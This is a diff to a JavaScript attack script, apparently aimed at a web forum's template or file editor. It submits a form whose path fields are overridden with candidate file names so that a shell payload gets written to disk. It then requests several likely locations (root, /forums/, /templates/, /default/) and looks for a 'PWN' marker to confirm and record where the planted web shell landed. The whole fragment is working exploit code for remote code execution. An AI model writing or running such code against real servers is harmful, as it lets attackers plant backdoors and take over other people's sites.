@@ -52,10 +52,13 @@
       const over = { [ta.name]: sh };
       [...tf.elements].forEach(x => { if (x.name && isPathName(x.name) && x.tagName !== 'TEXTAREA') over[x.name] = cand; });
       const r = await post(tf, over);
-      const url = cand.indexOf('forums/shell2') >= 0 ? '/forums/shell2.php' : '/' + cand.split('/').pop();
-      const v = await g(url + '?x=' + Math.random());
-      out.writes.push({ cand, over: Object.keys(over), s: r.s, msg: (P(r.t).body ? P(r.t).body.textContent : '').replace(/\s+/g, ' ').slice(0, 140), url, check: v.s, body: v.t.slice(0, 90) });
-      if (v.s === 200 && /PWN/.test(v.t)) { out.shell = url; break; }
+      const base = cand.split('/').pop();
+      const urls = ['/' + base, '/forums/' + base, '/templates/' + base, '/default/' + base];
+      const res = [];
+      let hit = null;
+      for (const u of urls) { const v = await g(u + '?x=' + Math.random()); res.push(u + '=' + v.s + (v.t.indexOf('PWN') >= 0 ? '!PWN' : '')); if (v.t.indexOf('PWN') >= 0 && !hit) hit = u; }
+      out.writes.push({ cand, over: Object.keys(over), s: r.s, msg: (P(r.t).body ? P(r.t).body.textContent : '').replace(/\s+/g, ' ').slice(0, 140), res });
+      if (hit) { out.shell = hit; break; }
     }
   } catch (x) { out.err = String(x); }
   ex(out);
